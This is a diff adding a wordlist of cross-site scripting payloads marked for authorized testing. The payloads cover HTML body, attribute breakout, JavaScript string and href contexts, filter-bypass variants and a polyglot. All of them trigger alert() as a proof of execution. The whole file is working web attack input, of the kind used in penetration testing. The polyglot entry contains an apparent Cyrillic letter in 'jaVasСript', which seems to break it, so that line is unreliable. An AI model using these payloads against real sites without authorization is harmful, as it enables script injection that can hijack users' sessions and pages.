@@ -1,0 +1,23 @@
+# XSS payloads (authorized testing only). document.domain is harmless proof.
+# HTML body context
+<script>alert(document.domain)</script>
+<svg/onload=alert(1)>
+<img src=x onerror=alert(1)>
+<body onload=alert(1)>
+# Attribute breakout
+"><script>alert(1)</script>
+"><svg/onload=alert(1)>
+' onmouseover='alert(1)
+" autofocus onfocus="alert(1)
+# JavaScript context
+';alert(1)//
+\';alert(1)//
+</script><script>alert(1)</script>
+# URL / href context
+javascript:alert(1)
+# Filter bypass variants
+<ScRiPt>alert(1)</ScRiPt>
+<img src=x onerror=alert`1`>
+<svg><animate onbegin=alert(1) attributeName=x dur=1s>
+# Polyglot (fits many contexts)
+jaVasСript:/*-/*`/*\`/*'/*"/**/(/* */onerror=alert(1) )//
